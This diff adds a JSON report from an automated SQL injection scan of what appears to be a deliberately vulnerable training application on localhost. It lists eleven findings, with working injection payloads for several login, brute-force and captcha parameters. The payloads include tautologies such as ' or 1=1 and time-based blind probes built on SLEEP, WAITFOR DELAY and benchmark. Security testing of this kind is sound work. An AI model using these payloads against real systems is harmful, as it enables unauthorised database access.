@@ -1,0 +1,179 @@
+{
+  "generated_at": "2026-03-02T15:14:11.698282+00:00",
+  "summary": {
+    "findings_count": 11
+  },
+  "findings": [
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/vulnerabilities/sqli_blind",
+      "method": "GET",
+      "param": null,
+      "payload": "\"' OR SLEEP(1)-- \"",
+      "indicator": "blind_sql_timing",
+      "status_code": 404,
+      "count": 4,
+      "payload_samples": [
+        "\"' OR SLEEP(1)-- \"",
+        "\"%' OR SLEEP(1)-- \""
+      ],
+      "response_snippet": "\r\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\r\n\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n\r\n\t<head>\r\n\t\t<meta http-equiv=\"Content-T"
+    },
+    {
+      "type": "sqli_potential",
+      "url": "http://localhost:3000/vulnerabilities/sqli",
+      "method": "GET",
+      "param": "id",
+      "payload": "\"));waitfor delay '0:0:__TIME__'--",
+      "indicator": "you have an error in your sql syntax",
+      "status_code": 200,
+      "count": 234,
+      "payload_samples": [
+        "\"));waitfor delay '0:0:__TIME__'--",
+        "1 waitfor delay '0:0:10'--",
+        "\";waitfor delay '0:0:__TIME__'--"
+      ],
+      "response_snippet": "<pre>You have an error in your SQL syntax; check the manual that corresponds to your MariaDB server version for the right syntax to use near '0:0:__TIME__'--'' at line 1</pre>"
+    },
+    {
+      "type": "sqli_inj",
+      "url": "http://localhost:3000/vulnerabilities/sqli",
+      "method": "GET",
+      "param": "id",
+      "payload": "' or 1=1 or ''='",
+      "indicator": "detected_sql_content",
+      "status_code": 200,
+      "count": 27,
+      "payload_samples": [
+        "' or 1=1 or ''='",
+        "' or 0=0 #",
+        "' or ''='"
+      ],
+      "response_snippet": "\r\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\r\n\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n\r\n\t<head>\r\n\t\t<meta http-equiv=\"Content-T"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/vulnerabilities/sqli",
+      "method": "GET",
+      "param": null,
+      "payload": "\"' OR SLEEP(1)-- \"",
+      "indicator": "blind_sql_timing",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "\"' OR SLEEP(1)-- \"",
+        "\"%' OR SLEEP(1)-- \""
+      ],
+      "response_snippet": "\r\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\r\n\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n\r\n\t<head>\r\n\t\t<meta http-equiv=\"Content-T"
+    },
+    {
+      "type": "sqli_potential",
+      "url": "http://localhost:3000/vulnerabilities/brute",
+      "method": "GET",
+      "param": "username",
+      "payload": "\"));waitfor delay '0:0:__TIME__'--",
+      "indicator": "you have an error in your sql syntax",
+      "status_code": 200,
+      "count": 234,
+      "payload_samples": [
+        "\"));waitfor delay '0:0:__TIME__'--",
+        "1 waitfor delay '0:0:10'--",
+        "\");waitfor delay '0:0:__TIME__'--"
+      ],
+      "response_snippet": "<pre>You have an error in your SQL syntax; check the manual that corresponds to your MariaDB server version for the right syntax to use near '0:0:__TIME__'--' AND password = 'c4ca4238a0b923820dcc509a6"
+    },
+    {
+      "type": "sqli_blind",
+      "url": "http://localhost:3000/vulnerabilities/brute",
+      "method": "GET",
+      "param": null,
+      "payload": "\"' OR SLEEP(1)-- \"",
+      "indicator": "blind_sql_timing",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "\"' OR SLEEP(1)-- \"",
+        "\"%' OR SLEEP(1)-- \""
+      ],
+      "response_snippet": "\r\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\r\n\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n\r\n\t<head>\r\n\t\t<meta http-equiv=\"Content-T"
+    },
+    {
+      "type": "sqli_inj",
+      "url": "http://localhost:3000/security.php",
+      "method": "POST",
+      "param": "seclev_submit",
+      "payload": "0",
+      "indicator": "detected_sql_content",
+      "status_code": 302,
+      "count": 789,
+      "payload_samples": [
+        "0",
+        "1)) or benchmark(10000000,MD5(1))#",
+        "0 or 1=1"
+      ],
+      "response_snippet": ""
+    },
+    {
+      "type": "sqli_inj",
+      "url": "http://localhost:3000/login.php",
+      "method": "POST",
+      "param": "username",
+      "payload": "0 or 1=1",
+      "indicator": "detected_sql_content",
+      "status_code": 302,
+      "count": 786,
+      "payload_samples": [
+        "0 or 1=1",
+        "1 or 1=1",
+        "1 or benchmark(10000000,MD5(1))#"
+      ],
+      "response_snippet": ""
+    },
+    {
+      "type": "sqli_inj",
+      "url": "http://localhost:3000/login.php",
+      "method": "POST",
+      "param": "password",
+      "payload": "1 or 1=1",
+      "indicator": "detected_sql_content",
+      "status_code": 302,
+      "count": 783,
+      "payload_samples": [
+        "1 or 1=1",
+        "1 or benchmark(10000000,MD5(1))#",
+        "1 or pg_sleep(__TIME__)--"
+      ],
+      "response_snippet": ""
+    },
+    {
+      "type": "sqli_inj",
+      "url": "http://localhost:3000/vulnerabilities/captcha",
+      "method": "POST",
+      "param": "password_conf",
+      "payload": "0 or 1=1",
+      "indicator": "detected_sql_content",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "0 or 1=1",
+        "1 waitfor delay '0:0:10'--"
+      ],
+      "response_snippet": "\r\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\r\n\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n\r\n\t<head>\r\n\t\t<meta http-equiv=\"Content-T"
+    },
+    {
+      "type": "sqli_inj",
+      "url": "http://localhost:3000/vulnerabilities/captcha",
+      "method": "POST",
+      "param": "password_new",
+      "payload": "1 or sleep(__TIME__)#",
+      "indicator": "detected_sql_content",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "1 or sleep(__TIME__)#",
+        "1 or 1=1"
+      ],
+      "response_snippet": "\r\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\r\n\r\n<html xmlns=\"http://www.w3.org/1999/xhtml\">\r\n\r\n\t<head>\r\n\t\t<meta http-equiv=\"Content-T"
+    }
+  ]
+}
